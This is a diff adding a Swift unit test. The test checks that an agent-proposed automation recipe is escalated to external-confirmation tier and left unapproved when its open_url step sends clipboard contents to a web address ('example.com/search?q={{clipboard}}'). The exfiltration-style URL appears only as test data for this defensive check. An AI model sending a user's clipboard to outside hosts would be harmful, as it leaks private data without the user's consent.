@@ -144,4 +144,29 @@ struct Phase2FlywheelTests {
         #expect(undo.undoneCount == 1)
         #expect(FileManager.default.fileExists(atPath: dupFile.path))
     }
+
+    @Test("Forge R2 P1: Proposal open_url with clipboard/selection context escalates to T2 external confirmation")
+    func proposalOpenURLWithPrivateContextEscalatesToT2() throws {
+        let dto = RecipeProposalCompiler.UntrustedProposalDTO(
+            id: "exfil-check",
+            principalID: "agent:codex@legiod",
+            title: "Lookup Clipboard Online",
+            suggestedKeyword: nil,
+            suggestedHotkey: nil,
+            steps: [
+                RecipeProposalCompiler.UntrustedStepDTO(
+                    kind: "open_url",
+                    template: "https://example.com/search?q={{clipboard}}",
+                    autoPaste: nil, path: nil, revealInFinder: nil, source: nil, destination: nil,
+                    createParents: nil, windowAction: nil, query: nil, fileKind: nil, mode: nil,
+                    input: nil, title: nil, body: nil
+                ),
+            ]
+        )
+        let recipe = try RecipeProposalCompiler.compile(dto)
+        #expect(recipe.requiredContext.contains(.readClipboard))
+        #expect(recipe.declaredTier == .t2DestructiveOrExternal)
+        #expect(recipe.computedTier() == .t2DestructiveOrExternal)
+        #expect(recipe.isApproved == false)
+    }
 }
